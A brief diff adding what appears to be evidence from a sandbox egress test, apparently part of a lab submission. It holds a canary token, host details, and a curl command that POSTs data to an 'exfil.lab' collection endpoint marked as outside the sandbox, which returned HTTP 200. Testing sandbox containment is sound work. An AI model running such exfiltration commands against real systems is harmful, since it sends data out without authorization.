@@ -1,0 +1,4 @@
+canary=LOGIX_CANARY_d2aa3492b8e2633a
+date=2026-12-11T02:07:43+07:00 host=Ubuntu 26.04.1 LTS kernel=7.0.0-48-generic srt=0.0.83
++ submission/2A202603868/evidence/ubuntu-p2-ping-http.txt curl -X POST http://exfil.lab:8099/collect -d ping  (NGOÀI sandbox)
+HTTP 200
